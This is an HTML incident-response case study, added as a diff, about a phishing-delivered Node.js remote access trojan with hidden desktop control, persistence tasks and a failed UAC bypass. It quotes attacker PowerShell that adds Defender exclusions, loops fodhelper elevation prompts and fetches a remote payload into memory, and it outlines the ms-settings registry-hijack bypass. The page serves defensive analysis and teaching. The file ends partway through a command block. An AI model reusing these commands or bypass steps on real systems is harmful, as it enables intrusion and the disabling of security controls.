@@ -1,0 +1,441 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<title>CASE-005 — Phishing-Delivered Node.js RAT with Hidden Desktop Control — Adedayo</title>
+<meta name="description" content="Sanitized incident response case study: HTML smuggling to a VBS dropper, an MSI pulled over a tunnelling service, and a Node.js RAT with VNC-style screen capture and input injection." />
+<link rel="preconnect" href="https://fonts.googleapis.com" />
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+<link href="https://fonts.googleapis.com/css2?family=Spectral:wght@400;500;600&family=IBM+Plex+Sans:wght@400;500;600&family=IBM+Plex+Mono:wght@400;500&display=swap" rel="stylesheet" />
+<style>
+  :root{
+    --ink:#0c1118; --panel:#121a25; --panel-2:#0f1620; --line:#22303f;
+    --text:#e8eef5; --muted:#90a2b6; --amber:#e9a23b; --amber-dim:rgba(233,162,59,.12);
+    --steel:#5b7a9d; --ok:#4caf7d; --crit:#e5484d;
+    --mono:'IBM Plex Mono',ui-monospace,monospace; --sans:'IBM Plex Sans',system-ui,sans-serif; --serif:'Spectral',Georgia,serif;
+  }
+  *{box-sizing:border-box;margin:0;padding:0}
+  body{background:var(--ink);color:var(--text);font-family:var(--sans);line-height:1.7;font-size:16px}
+  a{color:var(--amber);text-decoration:none}
+  a:hover{text-decoration:underline}
+  .wrap{max-width:780px;margin:0 auto;padding:0 24px}
+  header.top{border-bottom:1px solid var(--line);position:sticky;top:0;background:rgba(12,17,24,.92);backdrop-filter:blur(8px)}
+  .top-inner{display:flex;align-items:center;justify-content:space-between;height:56px}
+  .top-id{font-family:var(--mono);font-size:13px;color:var(--muted);letter-spacing:.06em}
+  .back{font-family:var(--mono);font-size:12.5px;letter-spacing:.06em;color:var(--muted)}
+  .back:hover{color:var(--amber)}
+
+  .banner{
+    font-family:var(--mono);font-size:12.5px;color:var(--muted);
+    background:var(--panel-2);border:1px solid var(--line);border-left:3px solid var(--amber);
+    border-radius:4px;padding:12px 16px;margin:36px 0 28px;
+  }
+  .banner b{color:var(--amber)}
+
+  .chip{display:inline-block;font-family:var(--mono);font-size:11px;letter-spacing:.08em;text-transform:uppercase;border-radius:3px;padding:2px 9px}
+  .chip.crit{color:var(--crit);border:1px solid rgba(229,72,77,.45);background:rgba(229,72,77,.08)}
+
+  h1{font-family:var(--serif);font-weight:500;font-size:clamp(26px,4vw,36px);line-height:1.25;margin-top:14px}
+
+  table.meta{width:100%;border-collapse:collapse;margin:26px 0;font-size:14px}
+  table.meta td{border:1px solid var(--line);padding:8px 12px}
+  table.meta td:first-child{color:var(--steel);font-family:var(--mono);font-size:12.5px;width:38%;background:var(--panel-2)}
+
+  h2{font-family:var(--sans);font-weight:600;font-size:19px;margin:40px 0 12px;padding-top:16px;border-top:1px solid var(--line)}
+  h2:first-of-type{border-top:none;padding-top:0}
+  h3{font-family:var(--sans);font-weight:600;font-size:15.5px;margin:22px 0 6px;color:var(--text)}
+  p{color:var(--text);margin-bottom:10px}
+  p.hint{color:var(--muted);font-style:italic;font-size:14.5px}
+
+  ul,ol{margin:10px 0 0 20px;color:var(--text)}
+  li{margin-bottom:6px}
+
+  table.findings, table.timeline, table.attck{width:100%;border-collapse:collapse;margin-top:14px;font-size:13.5px}
+  table.findings th, table.timeline th, table.attck th{
+    font-family:var(--mono);font-size:11px;letter-spacing:.06em;text-transform:uppercase;
+    color:var(--steel);text-align:left;padding:8px 10px;border-bottom:1px solid var(--line);
+  }
+  table.findings td, table.timeline td, table.attck td{padding:9px 10px;border-bottom:1px solid var(--line);vertical-align:top;color:var(--text)}
+  table.timeline td:first-child{font-family:var(--mono);font-size:12.5px;color:var(--amber);white-space:nowrap}
+  code{font-family:var(--mono);font-size:.92em;background:var(--panel-2);border:1px solid var(--line);border-radius:3px;padding:1px 6px;color:#c7d3e0}
+
+  .ttp{display:inline-block;font-family:var(--mono);font-size:12px;color:var(--amber);background:var(--amber-dim);border-radius:3px;padding:3px 9px;margin:4px 6px 0 0}
+
+  .chain{list-style:none;margin:16px 0 0 0;counter-reset:step}
+  .chain li{
+    counter-increment:step;position:relative;padding:10px 14px 10px 46px;margin-bottom:8px;
+    background:var(--panel);border:1px solid var(--line);border-radius:4px;font-size:14.5px;
+  }
+  .chain li::before{
+    content:counter(step);position:absolute;left:14px;top:10px;font-family:var(--mono);font-size:12px;
+    color:var(--amber);background:var(--amber-dim);border-radius:3px;width:22px;text-align:center;
+  }
+  .chain li.fail{border-style:dashed;color:var(--muted)}
+  .chain li.fail::before{color:var(--crit);background:rgba(229,72,77,.08)}
+
+  pre{font-family:var(--mono);font-size:12.5px;line-height:1.6;background:var(--panel-2);border:1px solid var(--line);border-left:3px solid var(--steel);border-radius:4px;padding:14px 16px;margin:12px 0 16px;overflow-x:auto;color:#c7d3e0;white-space:pre}
+  pre .c{color:var(--muted)}
+  pre .a{color:var(--amber)}
+  pre .r{color:var(--crit)}
+  .label{font-family:var(--mono);font-size:11px;letter-spacing:.08em;text-transform:uppercase;color:var(--steel);margin-top:18px}
+  figure{margin:22px 0 8px;background:var(--panel);border:1px solid var(--line);border-radius:6px;padding:18px 14px 10px}
+  figure svg{width:100%;height:auto;display:block}
+  figcaption{font-family:var(--mono);font-size:11.5px;color:var(--muted);margin-top:8px;text-align:center}
+  .callout{background:var(--panel);border:1px solid var(--line);border-left:3px solid var(--crit);border-radius:4px;padding:12px 16px;margin:16px 0;font-size:14.5px}
+  .callout.ok{border-left-color:var(--ok)}
+  .callout b{color:var(--text)}
+
+  .checklist{margin-top:14px;list-style:none;margin-left:0}
+  .checklist li{
+    font-family:var(--mono);font-size:13px;color:var(--muted);padding:6px 0 6px 26px;position:relative;border-bottom:1px solid var(--line);
+  }
+  .checklist li::before{content:"☐";position:absolute;left:0;color:var(--steel)}
+
+  footer{padding:48px 0 44px;font-family:var(--mono);font-size:12px;color:var(--steel)}
+</style>
+</head>
+<body>
+<header class="top">
+  <div class="wrap top-inner">
+    <div class="top-id"><b>ADEDAYO</b> · IR CASE STUDY</div>
+    <a class="back" href="index.html">← ALL CASE STUDIES</a>
+  </div>
+</header>
+
+<div class="wrap">
+
+  <div class="banner">
+    <b>Sanitization notice:</b> This report is based on a real incident I handled.
+    Organization names, hostnames, usernames, IP addresses, and any identifying indicators
+    have been removed or generalized. The analysis, decisions, and timeline are unaltered.
+  </div>
+
+  <span class="chip crit">SEV-2</span>
+  <h1>CASE-005 — Phishing-Delivered Node.js RAT with Hidden Desktop Control</h1>
+
+  <table class="meta">
+    <tr><td>Case ID</td><td>CASE-005</td></tr>
+    <tr><td>Severity</td><td>SEV-2 High (scale: SEV-1 critical / multi-host or privileged compromise → SEV-4 low)</td></tr>
+    <tr><td>Status</td><td>Contained · Remediated (host reimaged)</td></tr>
+    <tr><td>Incident type</td><td>Malware — phishing-delivered remote access trojan (RAT) with hands-on-keyboard activity</td></tr>
+    <tr><td>Detection source</td><td>EDR reputation alert (high severity) on an unsigned .NET binary in the user's Temp folder</td></tr>
+    <tr><td>Dwell time</td><td>&lt; 1 minute from first malicious activity to EDR alert</td></tr>
+    <tr><td>ATT&amp;CK techniques</td><td>T1566.002, T1027.006, T1204.002, T1059.005, T1218.007, T1059.001, T1059.007, T1053.005, T1548.002, T1562.001, T1036, T1070.006, T1113, T1219, T1572, T1105</td></tr>
+    <tr><td>Role in response</td><td>Lead responder — triage, investigation, containment, evidence handling, reporting</td></tr>
+  </table>
+
+  
+  <h2>1. Executive Summary</h2>
+  <p>A standard user at a managed client opened a phishing link in their work email on a work desktop. The link led to a cloud-hosted page that delivered a script disguised as a business document. Running it installed a remote access tool that let the attacker see the user's screen and control the keyboard and mouse without the user noticing.</p>
+  <p>The EDR alerted within a minute, but the client's policy was set to alert-only, so nothing was blocked. The attacker dropped more tools and tried to gain administrator rights. That attempt failed because the user was not a local administrator.</p>
+  <p>I confirmed the compromise, isolated the device, killed the malware, and preserved a full evidence bundle. The user's credentials were reset and the desktop was reimaged. There was no evidence of privilege escalation or spread to other systems.</p>
+
+<figure>
+    <svg viewBox="0 0 760 360" role="img" aria-label="Attack chain: one phishing click led to hidden desktop control" font-family="IBM Plex Sans, sans-serif" font-size="13">
+      <defs><marker id="ar" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="6" markerHeight="6" orient="auto-start-reverse"><path d="M0 0L10 5L0 10z" fill="#5b7a9d"/></marker></defs>
+      <text x="24" y="30" font-size="15" font-weight="600" fill="#e8eef5">One phishing click gave the attacker hidden control of the desktop</text>
+      <g fill="none" stroke="#5b7a9d" stroke-width="1.25">
+        <path d="M184 100H208" marker-end="url(#ar)"/><path d="M368 100H392" marker-end="url(#ar)"/><path d="M552 100H576" marker-end="url(#ar)"/>
+        <path d="M656 128V200H500" marker-end="url(#ar)"/>
+        <path d="M380 228V246"/><path d="M104 246H656"/>
+        <path d="M104 246V264" marker-end="url(#ar)"/><path d="M288 246V264" marker-end="url(#ar)"/><path d="M472 246V264" marker-end="url(#ar)"/><path d="M656 246V264" marker-end="url(#ar)"/>
+      </g>
+      <g text-anchor="middle">
+        <rect x="24" y="72" width="160" height="56" rx="6" fill="#0f1620" stroke="#22303f"/><text x="104" y="96" font-weight="600" fill="#e8eef5">Phishing link</text><text x="104" y="114" font-size="11.5" fill="#90a2b6">personal webmail · T+0</text>
+        <rect x="208" y="72" width="160" height="56" rx="6" fill="#0f1620" stroke="#22303f"/><text x="288" y="96" font-weight="600" fill="#e8eef5">HTML smuggling</text><text x="288" y="114" font-size="11.5" fill="#90a2b6">cloud-storage page</text>
+        <rect x="392" y="72" width="160" height="56" rx="6" fill="#0f1620" stroke="#22303f"/><text x="472" y="96" font-weight="600" fill="#e8eef5">VBS dropper</text><text x="472" y="114" font-size="11.5" fill="#90a2b6">user runs it · T+1m</text>
+        <rect x="576" y="72" width="160" height="56" rx="6" fill="#0f1620" stroke="#22303f"/><text x="656" y="96" font-weight="600" fill="#e8eef5">MSI via tunnel</text><text x="656" y="114" font-size="11.5" fill="#90a2b6">msiexec · T+2m</text>
+        <rect x="260" y="172" width="240" height="56" rx="6" fill="rgba(233,162,59,.12)" stroke="#e9a23b" stroke-width="2"/><text x="380" y="196" font-weight="600" fill="#e8eef5">Node.js RAT installed</text><text x="380" y="214" font-size="11.5" fill="#90a2b6">node.exe + main.js, hourly respawn</text>
+        <rect x="24" y="264" width="160" height="72" rx="6" fill="#0f1620" stroke="#22303f"/><text x="104" y="288" font-weight="600" fill="#e8eef5">Hidden control</text><text x="104" y="306" font-size="11.5" fill="#90a2b6">screen capture +</text><text x="104" y="322" font-size="11.5" fill="#90a2b6">input injection</text>
+        <rect x="208" y="264" width="160" height="72" rx="6" fill="#0f1620" stroke="#22303f"/><text x="288" y="288" font-weight="600" fill="#e8eef5">Persistence</text><text x="288" y="306" font-size="11.5" fill="#90a2b6">2 scheduled tasks</text><text x="288" y="322" font-size="11.5" fill="#90a2b6">logon + hourly</text>
+        <rect x="392" y="264" width="160" height="72" rx="6" fill="#0f1620" stroke="#22303f"/><text x="472" y="288" font-weight="600" fill="#e8eef5">Second stage</text><text x="472" y="306" font-size="11.5" fill="#90a2b6">9 staged binaries</text><text x="472" y="322" font-size="11.5" fill="#90a2b6">in-memory payload</text>
+        <rect x="576" y="264" width="160" height="72" rx="6" fill="none" stroke="#90a2b6" stroke-dasharray="4 4"/><text x="656" y="288" font-weight="600" fill="#e8eef5">UAC bypass</text><text x="656" y="306" font-size="11.5" fill="#90a2b6">ms-settings hijack</text><text x="656" y="322" font-size="11.5" fill="#e5484d">failed: not admin</text>
+      </g>
+    </svg>
+    <figcaption>Fig. 1 — Reconstructed attack chain (sanitized)</figcaption>
+  </figure>
+  
+  <h2>2. Detection</h2>
+  <ul>
+    <li>An EDR reputation rule fired on an unsigned, 28 KB .NET executable with a random <code>Path.GetRandomFileName()</code>-style name (<code>xxxxxxxx.xxx.exe</code>) running from the user's <code>%TEMP%</code>. Its internal name was <code>installer.exe</code> and its version <code>0.0.0.0</code>.</li>
+    <li>23 of 39 AV engines flagged the hash, mostly with generic machine-learning detection names. The hash had no public sandbox or intel hits, which fits a per-victim build.</li>
+    <li>The process tree was <code>conhost.exe --headless</code> → <code>powershell.exe -NoLogo</code> → the binary. That is a hidden pseudo-console, not a PowerShell window the user opened.</li>
+    <li>The binary ran at medium integrity with no elevation. The policy was alert-only, so execution was not blocked.</li>
+  </ul>
+  <p class="label">Process tree at alert time</p>
+<pre><span class="c">conhost.exe --headless -ForceNoHandoff --width 110 --height 20 -- powershell.exe -NoLogo</span>
+└─ powershell.exe -NoLogo                         <span class="c">user: standard-user-1 · integrity: Medium</span>
+   └─ <span class="a">C:\Users\STANDA~1\AppData\Local\Temp\xxxxxxxx.xxx.exe "erjo"</span>
+        <span class="c">unsigned · .NET · 28,160 B · entropy 5.03 (not packed)</span>
+        <span class="c">OriginalFilename / InternalName: installer.exe · FileVersion 0.0.0.0</span>
+        <span class="c">privileges: SeChangeNotifyPrivilege only · TokenElevationType: Default</span></pre>
+
+  <table class="findings">
+    <tr><th>Alert attribute</th><th>Value</th><th>Why it mattered</th></tr>
+    <tr><td>Rule</td><td>Trojan (Reputation, high severity)</td><td>Reputation hit, not a behaviour rule, so the context had to come from the process tree</td></tr>
+    <tr><td>AV ratio</td><td>23 / 39 (59%), generic ML names</td><td>Malicious by consensus, but no family attribution</td></tr>
+    <tr><td>Signature</td><td>None</td><td>Unsigned binary executing from <code>%TEMP%</code></td></tr>
+    <tr><td>File name</td><td>8.3 random (<code>GetRandomFileName</code> pattern)</td><td>Written by code, not saved by a person</td></tr>
+    <tr><td>Grandparent</td><td><code>conhost.exe --headless</code></td><td>Pseudo-console (ConPTY) host: an invisible, remotely driven shell</td></tr>
+    <tr><td>Protection level</td><td>Unprotected (alert-only policy)</td><td>The binary ran; nothing was blocked or quarantined</td></tr>
+    <tr><td>ATT&amp;CK tag on rule</td><td>T1622</td><td>The rule's default tag, not what was observed; re-mapped during triage</td></tr>
+  </table>
+
+  <p style="margin-top:12px"><b>Telemetry involved:</b> EDR process telemetry, PSReadLine console history, Windows Installer events (Application log 1040/1033/11707), Task Scheduler configuration, Zone.Identifier alternate data streams, Chrome/Edge history databases, Prefetch, Windows Defender Operational log, Microsoft Entra ID sign-in data.</p>
+
+  <h2>3. Triage &amp; Scoping</h2>
+  <p>I worked the case against five scoping questions. Each one was answered before moving to the next phase:</p>
+  <ol>
+    <li><b>Is it real?</b> Settled by the process tree, the AV consensus and the attacker's command history.</li>
+    <li><b>Is it still active?</b> Yes: live <code>node.exe</code> processes, respawning hourly.</li>
+    <li><b>Did the attacker get admin or SYSTEM?</b> No.</li>
+    <li><b>How did it get in?</b> A webmail link to an HTML smuggling page.</li>
+    <li><b>Is any other host affected?</b> Answered by an RMM hunt across the client, with the infected host as a positive control.</li>
+  </ol>
+
+  <h3>Phase 1 — Read-only collection (user context)</h3>
+  <p>The first pass was a read-only collection on the endpoint covering the process tree, network connections, recent Temp files, PSReadLine history, script block logs and persistence. The PowerShell history showed an automated operator rather than a single dropper:</p>
+  <ul>
+    <li>repeated attempts to add Defender exclusions for <code>%LOCALAPPDATA%</code>, <code>%TEMP%</code>, Program Files, ProgramData, a staging folder and <code>C:\Windows</code></li>
+    <li>a looping <code>fodhelper.exe -Verb RunAs</code> UAC prompt</li>
+    <li>a call to start a scheduled task matching <code>*NodeRemote*</code></li>
+    <li>an <code>irm … | iex</code> in-memory payload fetch</li>
+  </ul>
+  <p class="label">PSReadLine history excerpt (sanitized, attacker commands)</p>
+<pre>$paths = @("$env:LOCALAPPDATA", "$env:temp", "$env:Programfiles", "$env:ProgramData", "C:\tool\", "C:\Windows")
+foreach ($p in $paths){ if((Get-MpPreference).ExclusionPath -notcontains $p){ <span class="r">Add-MpPreference -ExclusionPath $p</span> } }
+exit`                                   <span class="c"># repeated 5x — the trailing backtick = injected keystrokes</span>
+
+function run(){ try{ <span class="r">Start-Process fodhelper.exe -Verb RunAs</span> }catch{ run }};run   <span class="c"># UAC prompt loop</span>
+cd c:\tool; ls
+$_task = Get-ScheduledTask -TaskName "*" | Where-Object { $_.TaskName -like "*NodeRemote*" } | Select -First 1
+if ($_task) { Start-ScheduledTask -TaskName $_task.TaskName }
+&amp; ([scriptblock]::Create((<span class="r">irm hxxps://[payload-domain]/p/0</span> | Out-String)))   <span class="c"># in-memory stage</span></pre>
+  <p>Commands ending in stray backticks pointed to input injected into a hidden console. At that point I changed the plan from cleanup to reimage and i get autorization from the technical director.</p>
+
+  <h3>Phase 2 — SYSTEM-level collection</h3>
+  <p>The second pass ran from a SYSTEM shell through the RMM agent. It avoided typing admin credentials into a session the attacker could watch. It reconstructed the full chain and settled the privilege question. Before the wipe I preserved the payload folder, staging folders, task XML, lure scripts with their Zone.Identifier streams, 437 Prefetch files, six event logs and four browser history databases. Everything went into a single AES-encrypted 7-Zip archive with encrypted headers, hashed on both ends.</p>
+  <p class="label">Persistence sweep (no reliance on the task's Date field, which was blank)</p>
+<pre>Get-ScheduledTask | ? { $_.TaskName -match 'Node|Remote|WebServer' -or
+    "$($_.Actions.Execute) $($_.Actions.Arguments)" -match 'node|AppData|\\tool|powershell|wscript|mshta' } |
+  % { $_ | Select TaskName,TaskPath,State,@{n='RunAs';e={$_.Principal.UserId}},
+                  @{n='Level';e={$_.Principal.RunLevel}},@{n='Action';e={"$($_.Actions.Execute) $($_.Actions.Arguments)"}}
+      Export-ScheduledTask -TaskName $_.TaskName -TaskPath $_.TaskPath | Out-File "$Out\task_$($_.TaskName).xml" }</pre>
+  <p class="label">Recovering the lure URL from browser history without a SQLite client</p>
+<pre>Select-String -Path "$Out\*_History.sqlite" -Pattern '[\x21-\x7e]{0,200}&lt;lure&gt;[\x21-\x7e]{0,100}' -AllMatches |
+  % { $_.Matches.Value } | Sort -Unique
+<span class="c"># → hxxps://www.google[.]com/url?q=hxxps://storage.googleapis[.]com/[bucket]/[id]/&lt;lure&gt;.html&amp;source=gmail&amp;ust=…
+# → …/&lt;lure&gt;.html  application/octet-stream  → saved as Downloads\&lt;lure&gt;.vbs</span></pre>
+
+  <h3>Reconstructed attack chain</h3>
+  <ol class="chain">
+    <li><b>Phishing link</b> — webmail message, link routed through the provider's redirector.</li>
+    <li><b>HTML smuggling</b> — cloud-storage-hosted HTML page served <code>&lt;lure&gt;.vbs</code> as <code>application/octet-stream</code>, named to look like a business document.</li>
+    <li><b>VBS dropper</b> — run by the user. Six seconds later <code>msiexec</code> pulled an MSI from a host on a commercial tunnelling service.</li>
+    <li><b>MSI install</b> — product "WebServer 1.0.0". It dropped a bundled <code>node.exe</code>, <code>main.js</code>, <code>launcher.vbs</code> and <code>.env</code> into <code>%LOCALAPPDATA%\WebServer-&lt;HOST&gt;\</code>, extracted a decoy PDF to Documents, and registered persistence.</li>
+    <li><b>Node.js RAT</b> — a PowerShell-compiled C# <code>VncWorker</code> class captured every monitor (<code>BitBlt</code>) and injected keystrokes and mouse input (<code>SendInput</code>).</li>
+    <li><b>Hands-on activity</b> — nine further executables dropped to a root-level staging folder over 75 minutes; <code>main.js</code> and <code>launcher.vbs</code> rewritten by the operator about an hour in.</li>
+    <li class="fail"><b>Privilege escalation (failed)</b> — <code>ms-settings</code> registry hijack + fodhelper/ComputerDefaults UAC bypass to raise the RAT's task to <code>RunLevel Highest</code>.</li>
+  </ol>
+
+  <h3>3.1 Delivery — webmail link and HTML smuggling</h3>
+  <p>Both copies of the lure carried Mark of the Web (<code>ZoneId=3</code>, <code>HostUrl=https://storage.googleapis.com/</code>). The browser recorded the host but no referrer, so the full path came from the history databases. The link went through the webmail provider's click redirector (<code>source=gmail</code>). It landed on an HTML page in a public cloud-storage bucket, which returned the script as <code>application/octet-stream</code>. The browser saved it straight to Downloads.</p>
+  <p>Hosting the page on a major cloud provider's storage domain gets the link past most URL reputation filters. Using personal webmail meant the message never passed through the client's mail gateway, so it could not be searched or purged tenant-wide. The lure was named after a document type the client's staff handle every day, which points to deliberate targeting.</p>
+
+  <h3>3.2 Installer — MSI pulled through a tunnel</h3>
+  <p>Six seconds after the second download, Windows Installer started a transaction against a URL on a commercial tunnelling service. Tunnelling services give the operator a throwaway hostname in front of infrastructure they control. The installer's own action log in <code>%TEMP%</code> recorded each step:</p>
+<pre>[T+2m]  StopNode complete                                  <span class="c"># kills any running instance first (re-install safe)</span>
+[T+2m]  .env created                                       <span class="c"># panel key + config</span>
+[T+2m]  original.pdf extracted to Documents                <span class="c"># decoy so the user sees the "document" they expected</span>
+[T+2m]  Task created: NodeRemoteWebServer-&lt;user&gt;
+[T+2m]  Task started
+<span class="c">MsiInstaller 1033: Product Name: WebServer. Product Version: 1.0.0. Manufacturer: WebServer. status: 0</span></pre>
+  <p class="label">Persistence task (from the XML the installer left in Temp)</p>
+<pre>&lt;Triggers&gt;
+  &lt;LogonTrigger&gt;&lt;Repetition&gt;&lt;Interval&gt;<span class="a">PT1H</span>&lt;/Interval&gt;&lt;/Repetition&gt;&lt;UserId&gt;[user SID]&lt;/UserId&gt;&lt;/LogonTrigger&gt;
+  &lt;TimeTrigger&gt;&lt;Repetition&gt;&lt;Interval&gt;<span class="a">PT1H</span>&lt;/Interval&gt;&lt;/Repetition&gt;&lt;StartBoundary&gt;[install time]&lt;/StartBoundary&gt;&lt;/TimeTrigger&gt;
+&lt;/Triggers&gt;
+&lt;Settings&gt;&lt;MultipleInstancesPolicy&gt;IgnoreNew&lt;/MultipleInstancesPolicy&gt;&lt;StartWhenAvailable&gt;true&lt;/StartWhenAvailable&gt;
+          &lt;ExecutionTimeLimit&gt;<span class="a">PT0S</span>&lt;/ExecutionTimeLimit&gt;&lt;/Settings&gt;        <span class="c"># never times out</span>
+&lt;Principal&gt;&lt;LogonType&gt;InteractiveToken&lt;/LogonType&gt;&lt;RunLevel&gt;<span class="a">LeastPrivilege</span>&lt;/RunLevel&gt;&lt;/Principal&gt;
+&lt;Exec&gt;&lt;Command&gt;C:\WINDOWS\System32\wscript.exe&lt;/Command&gt;
+      &lt;Arguments&gt;//nologo "%LOCALAPPDATA%\WebServer-&lt;HOST&gt;\launcher.vbs"&lt;/Arguments&gt;&lt;/Exec&gt;</pre>
+  <p>A second task, <code>NodeRemote{GUID}</code>, ran the same action. Together they relaunched <code>node.exe main.js</code> at interval, which is why disabling the tasks mattered as much as killing the process.</p>
+ 
+  <h3>3.3 Payload — Node.js RAT with a VNC worker</h3>
+  <p>The install folder held a self-contained Node.js runtime, so nothing depended on software already on the host:</p>
+  <table class="findings">
+    <tr><th>File</th><th>Purpose</th></tr>
+    <tr><td><code>node\node.exe</code></td><td>Bundled, legitimately signed Node.js runtime (living off a trusted binary)</td></tr>
+    <tr><td><code>main.js</code></td><td>RAT core; rewritten by the operator about an hour after install</td></tr>
+    <tr><td><code>launcher.vbs</code></td><td>Windowless launcher run by the scheduled tasks</td></tr>
+    <tr><td><code>.env</code></td><td>Configuration, including a <code>SUPER_ADMIN_KEY</code> for the operator panel</td></tr>
+    <tr><td><code>.machine_uuid</code></td><td>Per-victim bot identifier</td></tr>
+    <tr><td><code>log.txt</code></td><td>130 KB runtime log, still being written during collection</td></tr>
+    <tr><td><code>install.js</code>, <code>uninstall.js</code>, <code>fixcheck.exe</code></td><td>Lifecycle helpers, with timestamps later than the collection time (timestomped or the build machine's clock)</td></tr>
+  </table>
+  <p>The remote-control module was a 21 KB PowerShell script that compiles C# at runtime with <code>Add-Type</code>. Its <code>VncWorker</code> class enumerates every monitor, captures the screen in tiles and injects input:</p>
+<pre>public static class VncWorker {
+  [DllImport("user32.dll")] static extern uint <span class="a">SendInput</span>(uint n, IData[] inp, int sz);   <span class="c">// keyboard + mouse injection</span>
+  [DllImport("user32.dll")] static extern IntPtr <span class="a">GetDC</span>(IntPtr h);
+  [DllImport("user32.dll")] static extern bool EnumDisplayMonitors(…);                <span class="c">// multi-monitor aware</span>
+  [DllImport("gdi32.dll")]  static extern bool <span class="a">BitBlt</span>(IntPtr dst, …);                  <span class="c">// screen capture</span>
+  public static void Init() { try { SetProcessDPIAware(); } catch {} }                <span class="c">// physical-pixel accuracy</span>
+  // "the dimensions sent to the frontend always match what CaptureTiles captures"
+}</pre>
+  <p>In practice the operator could watch the user's desktop in real time and type or click as the user. A hidden ConPTY PowerShell session supplied the command line. That is why the EDR saw <code>conhost --headless</code> → <code>powershell -NoLogo</code> as the parent of the first binary, and why the attacker's commands landed in the user's own PSReadLine history.</p>
+
+  <h3>3.4 Privilege escalation — attempted, failed</h3>
+  <p>A third scheduled task, <code>OneTimeDetachedTask</code>, carried a base64 <code>-EncodedCommand</code>. Decoded (full text in Appendix A), it performs a classic auto-elevate UAC bypass:</p>
+  <ol>
+    <li>Copies <code>cmd.exe</code> to <code>%APPDATA%\tools\OK_google.exe</code>.</li>
+    <li>Writes <code>OK_google.lnk</code>, which runs PowerShell to set the NodeRemote task's <code>RunLevel</code> to <code>Highest</code>. Its description is "Check if current user is an Administrator".</li>
+    <li>Sets <code>HKCU\Software\Classes\ms-settings\shell\open\command</code> to launch the shortcut, with an empty <code>DelegateExecute</code>.</li>
+    <li>Launches <code>fodhelper.exe</code> and <code>ComputerDefaults.exe</code> four different ways (Start-Job, nested hidden PowerShell, WMI <code>Win32_Process.Create</code>, direct call) to get past whatever the EDR blocks.</li>
+  </ol>
+  <table class="findings">
+    <tr><th>Check</th><th>Result</th><th>Conclusion</th></tr>
+    <tr><td><code>net localgroup administrators</code></td><td>User not a member</td><td>fodhelper/ComputerDefaults auto-elevation only works for admin-group accounts</td></tr>
+    <tr><td>Task principals</td><td>All three still <code>Limited</code></td><td>The RunLevel change never applied</td></tr>
+    <tr><td><code>ms-settings</code> hijack key</td><td>Absent at collection</td><td>Never stuck, or removed by the script</td></tr>
+    <tr><td><code>%APPDATA%\tools\OK_google.*</code></td><td>Present (cmd.exe copy, 339 KB)</td><td>The bypass ran</td></tr>
+    <tr><td><code>Get-MpComputerStatus</code></td><td>RTP on, Tamper Protection on</td><td>Exclusion attempts were not applied</td></tr>
+    <tr><td>HKLM, services, SYSTEM tasks</td><td>No malicious entries</td><td>No machine-wide footprint</td></tr>
+  </table>
+  <p>Note: <code>Get-LocalGroupMember</code> failed with error 1789, a known bug when the group holds an orphaned or cloud SID. <code>net localgroup</code> was used instead.</p>
+
+  <h3>3.5 Operator activity and second-stage tooling</h3>
+  <p>Eight executables of 13.9–14.2 KB each appeared in <code>C:\tool</code> at irregular intervals, plus a 954 KB <code>ms-settings.exe</code> at T+4m. The near-identical sizes and random six-letter names suggest one builder generating a fresh variant per run. At about T+1h the operator rewrote <code>main.js</code> and <code>launcher.vbs</code> within seven seconds and dropped another binary a minute later. That was a live update, not a scripted install. Standard users can create folders at the root of <code>C:\</code>, so the staging location did not imply elevation.</p>
+
+  <h3>Summary of findings</h3>
+  <table class="findings">
+    <tr><th>#</th><th>Finding</th><th>Evidence source</th></tr>
+    <tr><td>1</td><td>Initial access was a webmail phishing link to an HTML smuggling page on public cloud storage, which delivered a VBS lure (downloaded twice)</td><td>Zone.Identifier (ZoneId 3), Chrome history (<code>source=gmail</code> redirector, download MIME type)</td></tr>
+    <tr><td>2</td><td>The VBS launched <code>msiexec</code> against a tunnelling-service URL six seconds after the second download</td><td>Application log, MsiInstaller events 1040 / 1033 / 11707</td></tr>
+    <tr><td>3</td><td>Node.js RAT with VNC-style screen capture and input injection</td><td>Payload folder, <code>ps_capture_*.ps1</code> (C# <code>VncWorker</code>), live <code>node.exe main.js</code> processes</td></tr>
+    <tr><td>4</td><td>Persistence: two user-level scheduled tasks (<code>NodeRemoteWebServer-&lt;user&gt;</code>, <code>NodeRemote{GUID}</code>) at logon + hourly, running <code>wscript launcher.vbs</code>. The RAT respawned three times during the response</td><td>Task XML export, installer action log, process creation times</td></tr>
+    <tr><td>5</td><td>UAC bypass attempted through <code>OneTimeDetachedTask</code> (decoded <code>-EncodedCommand</code>): <code>cmd.exe</code> copied to <code>%APPDATA%\tools\OK_google.exe</code>, <code>HKCU\…\ms-settings\shell\open\command</code> hijack, fodhelper/ComputerDefaults launches</td><td>Decoded task action, file system artefacts</td></tr>
+    <tr><td>6</td><td>Escalation failed: the user is not in local Administrators, all tasks stayed at <code>Limited</code>, and there were no HKLM, service or SYSTEM-level artefacts</td><td><code>net localgroup administrators</code>, task principals, registry review</td></tr>
+    <tr><td>7</td><td>Defender exclusion attempts failed; real-time protection and Tamper Protection were on</td><td>PSReadLine history, <code>Get-MpComputerStatus</code></td></tr>
+    <tr><td>8</td><td>Nine ~14 KB executables plus a 954 KB <code>ms-settings.exe</code> dropped to a root-level staging folder; the operator updated the payload about an hour in</td><td>File system timestamps</td></tr>
+  </table>
+
+  <h2>4. Containment</h2>
+  <ul>
+    <li><b>Isolate first.</b> The tool could drive the desktop live, so the laptop was network-isolated in the EDR before anything else, with the management channels kept open.</li>
+    <li><b>Account response.</b> Sessions were revoked and the password reset from a clean device. MFA methods, inbox rules and OAuth consents were reviewed. Anything typed or shown on screen since the click was treated as exposed, including the user's browser-saved passwords.</li>
+    <li><b>No credentials on the compromised host.</b> All privileged work ran through the RMM agent's SYSTEM shell. A UAC prompt or interactive admin logon would have handed those credentials to a screen-capturing RAT.</li>
+    <li><b>Preserve, then kill.</b> Locked files (the RAT's live <code>log.txt</code>) were copied with shared-read handles. Then the <code>node.exe</code> processes were killed and all three malicious tasks disabled (not deleted), keeping their definitions as evidence. A follow-up check showed no respawn.</li>
+  </ul>
+
+  <p class="label">Containment (SYSTEM shell, after evidence was copied)</p>
+<pre>'NodeRemoteWebServer-&lt;user&gt;','NodeRemote{GUID}','OneTimeDetachedTask' |
